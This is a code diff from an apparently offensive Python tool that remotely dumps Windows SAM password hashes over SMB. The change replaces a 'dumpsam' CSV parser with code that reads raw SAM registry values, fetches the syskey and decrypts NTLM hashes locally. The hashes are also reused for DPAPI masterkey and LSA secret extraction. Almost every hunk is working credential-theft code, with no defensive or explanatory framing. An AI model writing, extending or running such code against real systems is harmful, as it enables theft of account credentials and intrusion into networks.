@@ -358,43 +358,15 @@ def _syskey_from_output(raw):
 
 # ── SAM hashes ────────────────────────────────────────────────────────────────
 
-def _dump_sam(hostname, raw_csv, out, verbose=False):
-    out.append(f'\n[*] SAM Hashes ({hostname})')
+def _dump_sam(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
+    """Read raw SAM F/V values via Reg, decrypt locally. Works across all OS versions."""
+    out.append(f'\n[*] SAM Hashes ({host})')
     out.append('-' * 60)
-    hashes = {}
-    reader = csv.DictReader(io.StringIO(raw_csv))
-    try:
-        fieldnames = reader.fieldnames
-    except Exception:
-        fieldnames = None
-    if verbose and fieldnames:
-        print(f'  [dbg] CSV columns: {fieldnames}', file=sys.stderr)
-    for row in reader:
-        user = (row.get('AccountName') or row.get('Account Name')
-                or row.get('Name') or '').strip()
-        rid  = (row.get('Rid') or row.get('RID') or row.get('RelativeId')
-                or '').strip().replace(',', '')
-        nt   = (row.get('NtlmHashText') or row.get('NtlmHash')
-                or row.get('NT Hash') or row.get('Hash')
-                or EMPTY_NT).strip()
-        if user:
-            out.append(f'{user}:{rid}:{EMPTY_LM}:{nt}:::')
-            hashes[user.lower()] = nt
-        elif verbose:
-            print(f'  [dbg] row with no user match: {dict(row)}', file=sys.stderr)
-    if not hashes and raw_csv.strip():
-        print(f'  [!] SAM CSV had data but no hashes parsed — check column names',
-              file=sys.stderr)
-    return hashes
-
-
-def _dump_sam_fallback(host, auth, syskey_hex, out, verbose=False, smb_flags=None):
-    """When dumpsam chokes (e.g. 2012R2 NullRef), pull raw F/V values via Reg and decrypt here."""
     if smb_flags is None:
         smb_flags = []
 
     if not syskey_hex or syskey_hex == '(not retrieved)':
-        print('  [!] SAM fallback needs syskey', file=sys.stderr)
+        print('  [!] SAM decrypt needs syskey', file=sys.stderr)
         return {}
 
     bootkey = bytes.fromhex(syskey_hex)
@@ -416,14 +388,14 @@ def _dump_sam_fallback(host, auth, syskey_hex, out, verbose=False, smb_flags=Non
             print(f'  [dbg] SAM F value not found in list output', file=sys.stderr)
             for i, line in enumerate(f_raw.splitlines()[:5]):
                 print(f'  [dbg] F-list line {i}: {line[:120]}', file=sys.stderr)
-        print('  [!] SAM fallback: could not read domain F value', file=sys.stderr)
+        print('  [!] SAM: could not read domain F value', file=sys.stderr)
         return {}
     f_value = bytes.fromhex(f_hex)
 
     # Step 2: Derive the hashed bootkey from SAM F value
     hashed_bootkey = _sam_hashed_bootkey(f_value, bootkey)
     if not hashed_bootkey:
-        print('  [!] SAM fallback: could not derive hashed bootkey', file=sys.stderr)
+        print('  [!] SAM: could not derive hashed bootkey', file=sys.stderr)
         return {}
     if verbose:
         print(f'  [dbg] hashed bootkey: {hashed_bootkey.hex()[:16]}...',
@@ -1778,14 +1750,14 @@ def _fetch_dpapi_system(host: str, auth: list, verbose: bool) -> str:
 
 
 def _fetch_sam_nt_hashes(host: str, auth: list, verbose: bool) -> dict:
-    raw = _reg('dumpsam', auth, host,
-               ['-BackupSemantics', '-ConsoleOutputStyle', 'Csv'], verbose)
-    hashes = {}
-    for row in csv.DictReader(io.StringIO(raw)):
-        user = row.get('AccountName', '').strip().lower()
-        nt   = (row.get('NtlmHashText', '') or EMPTY_NT).strip()
-        if user:
-            hashes[user] = nt
+    """Re-fetch SAM hashes for DPAPI masterkey decrypt when not already available."""
+    sk_raw, _rc = _run(REG_BIN, 'syskey', auth,
+                        [host, '-BackupSemantics'], verbose=verbose)
+    syskey = _syskey_from_output(sk_raw)
+    if syskey == '(not retrieved)':
+        return {}
+    out_lines = []
+    hashes = _dump_sam(host, auth, syskey, out_lines, verbose=verbose)
     return hashes
 
 
@@ -2185,28 +2157,9 @@ def dump_host(host, args, auth):
                 if args.sam:
                     if args.verbose:
                         print(f'[*] {host}: SAM hashes', file=sys.stderr)
-                    sam_raw, sam_rc = _run(REG_BIN, 'dumpsam', auth,
-                                          [host, '-BackupSemantics', '-ConsoleOutputStyle', 'Csv'] + _smb_flags,
-                                          verbose=args.verbose)
-                    if args.verbose:
-                        print(f'  [dbg] dumpsam rc={sam_rc} len={len(sam_raw)}',
-                              file=sys.stderr)
-                        if sam_raw.strip():
-                            for i, line in enumerate(sam_raw.splitlines()[:5]):
-                                print(f'  [dbg] line {i}: {line[:120]}', file=sys.stderr)
-                    if not sam_raw.strip() and sam_rc != 0:
-                        print(f'  [!] dumpsam returned no data (rc={sam_rc})',
-                              file=sys.stderr)
-                    sam_hashes = _dump_sam(host, sam_raw, sec_sam,
-                                             verbose=args.verbose)
-
-                    if not sam_hashes and syskey_val != '(not retrieved)':
-                        print('  [*] Titanis dumpsam returned no hashes — '
-                              'falling back to raw registry + local decrypt',
-                              file=sys.stderr)
-                        sam_hashes = _dump_sam_fallback(
-                            host, auth, syskey_val, sec_sam,
-                            verbose=args.verbose, smb_flags=_smb_flags)
+                    sam_hashes = _dump_sam(
+                        host, auth, syskey_val, sec_sam,
+                        verbose=args.verbose, smb_flags=_smb_flags)
 
                 nlkm_hex = None
                 if args.lsa:
